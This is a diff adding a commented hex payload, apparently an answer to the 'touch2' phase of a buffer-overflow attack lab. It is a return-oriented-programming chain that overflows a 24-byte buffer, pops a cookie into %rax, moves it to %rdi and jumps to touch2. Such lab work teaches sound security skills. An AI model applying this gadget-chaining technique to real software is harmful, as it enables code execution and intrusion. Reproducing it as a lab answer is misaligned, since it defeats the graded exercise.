@@ -1,0 +1,7 @@
+00 00 00 00 00 00 00 00  /* Buffer: 24 bytes */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+13 1e 40 00 00 00 00 00  /* gadget 1: popq %rax; ret @ 0x401e13 */
+54 8c ce 7a 00 00 00 00  /* cookie value 0x7ace8c54 (popped into %rax) */
+24 1e 40 00 00 00 00 00  /* gadget 2: movq %rax,%rdi; ret @ 0x401e24 */
+5d 1c 40 00 00 00 00 00  /* touch2 @ 0x401c5d */
